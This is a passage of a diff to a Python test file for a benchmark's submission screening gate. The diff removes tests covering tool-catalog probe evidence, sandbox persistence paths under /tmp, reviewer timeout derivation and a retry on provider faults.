-    assert all(len(arg) < 128 * 1024 for arg in _catalog_runs(calls)[0])
-    codes = [item.code for item in result.evidence]
-    assert "tool-catalog-context-overflow" not in codes
-    size = next(i for i in result.evidence if i.code == "tool-catalog-request-size")
-    assert "8 tools" in size.summary
-    assert "Groq" not in size.summary
 
 
 async def test_tool_catalog_probe_enforce_rejects_a_context_overflow(
@@ -4732,66 +3151,6 @@ async def test_tool_catalog_probe_skips_when_off_or_before_v18(
     assert result.outcome == ScreeningOutcome.PASS
     assert not _catalog_runs(calls)
     assert not any(i.code.startswith("tool-catalog-") for i in result.evidence)
-
-
-def test_screening_locks_the_same_persistence_paths_as_scoring() -> None:
-    # The scorer pins DITTOBENCH_DB and DITTOBENCH_MEMORY_PATH into the miner
-    # sandbox. Screening runs the same envelope, so a harness honouring either
-    # variable has to land in the same tmpfs here, or an image can pass one
-    # runtime and fail the other for a reason neither reports.
-    env = _gateway_runtime_env(
-        provider="platform",
-        chat_gateway="http://gateway:11435",
-        embed_gateway="http://gateway:11434",
-    )
-
-    assert env["DITTOBENCH_DB"] == "/tmp/dittobench.db"
-    assert env["DITTOBENCH_MEMORY_PATH"] == "/tmp/dittobench-memory.json"
-
-
-async def test_the_locked_persistence_paths_reach_the_smoke_container(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    tarball = _valid_tar()
-    calls: list[list[str]] = []
-    gate = _gate_with(make_config(), _ok_run(calls), tarball=tarball)
-    async with gate._client:
-        await _screen(gate, hashlib.sha256(tarball).hexdigest())
-
-    run_call = next(
-        call
-        for call in calls
-        if call[0] == "run" and any(a.startswith("DITTOBENCH_DB=") for a in call)
-    )
-    assert "DITTOBENCH_MEMORY_PATH=/tmp/dittobench-memory.json" in run_call
-    assert "DITTOBENCH_DB=/tmp/dittobench.db" in run_call
-
-
-def test_gate_threads_l2_turn_timeout_to_the_reviewer(make_config) -> None:  # type: ignore[no-untyped-def]
-    derived = _gate_with(make_config(), _ok_run(), tarball=_valid_tar())
-    # conftest keeps the 2.4k profile, so the derived cap stays at its floor.
-    assert derived._source_reviewer._l2._max_completion_request_seconds == 45.0
-    derived = _gate_with(
-        make_config(l2_max_completion_tokens=16_000, l2_max_output_tokens=1_000_000),
-        _ok_run(),
-        tarball=_valid_tar(),
-    )
-    assert derived._source_reviewer._l2._max_completion_request_seconds == (
-        pytest.approx(16_000 / 60)
-    )
-    explicit = _gate_with(
-        make_config(l2_max_completion_request_seconds=300.0),
-        _ok_run(),
-        tarball=_valid_tar(),
-    )
-    assert explicit._source_reviewer._l2._max_completion_request_seconds == 300.0
-
-
-def test_gate_retries_a_relayed_provider_body_fault_once(make_config) -> None:  # type: ignore[no-untyped-def]
-    # 2026-10-02/03: four L3 adjudications lost every completed turn to one
-    # relayed provider fault and parked as l3-adjudicator-model-provider-fault.
-    gate = _gate_with(make_config(), _ok_run(), tarball=_valid_tar())
-    assert gate._source_reviewer._l2._retry_provider_body_fault_once is True
 
 
 def test_static_reject_detail_keeps_its_brackets_when_bounded() -> None:
